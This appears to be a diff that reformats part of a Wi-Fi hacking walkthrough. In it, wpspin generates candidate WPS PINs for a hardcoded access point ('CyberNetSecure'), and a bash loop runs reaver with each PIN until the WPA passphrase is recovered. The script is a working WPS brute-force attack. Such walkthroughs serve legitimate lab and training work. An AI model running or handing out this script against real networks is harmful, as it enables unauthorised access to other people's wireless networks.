@@ -392,6 +392,8 @@ wpspin -A D8:D7:3D:EB:29:D5 | grep -Eo '\b[0-9]{8}\b' | tr
 Upon reading the file 'pins.txt' – we get all the possible PINS.
 
 Now, we will use the following bash script:
+
+```bash
 #!/bin/bash
 
 # We add generated PINs into this list
@@ -399,25 +401,19 @@ PINS=$(cat pins.txt)
 
 for PIN in $PINS
 do
-```bash
-echo Attempting PIN: $PIN
-```
-# Run reaver and capture its output
-OUTPUT=$(sudo reaver --max-attempts=1 -l 100 -r 3:45 -i
-mon0 -b D8:D7:3D:EB:29:D5 -c 1 -p $PIN)
+    echo "Attempting PIN: $PIN"
+    # Run reaver and capture its output
+    OUTPUT=$(sudo reaver --max-attempts=1 -l 100 -r 3:45 -i mon0 -b D8:D7:3D:EB:29:D5 -c 1 -p "$PIN")
 
-# Check if the output contains 'PSK'
-if echo "$OUTPUT" | grep -q "PSK"; then
-```bash
-echo "PIN and PSK found"
-echo "PIN: $PIN"
-echo "Reaver Output: $OUTPUT"
-break
-```
-fi
+    # Check if the output contains 'PSK'
+    if echo "$OUTPUT" | grep -q "PSK"; then
+        echo "PIN and PSK found"
+        echo "PIN: $PIN"
+        echo "Reaver Output: $OUTPUT"
+        break
+    fi
 done
 
-```bash
 echo "PIN Guesses Complete"
 ```
 *note – the BSSID of 'CyberNetSecure' is hardcoded to the script. *
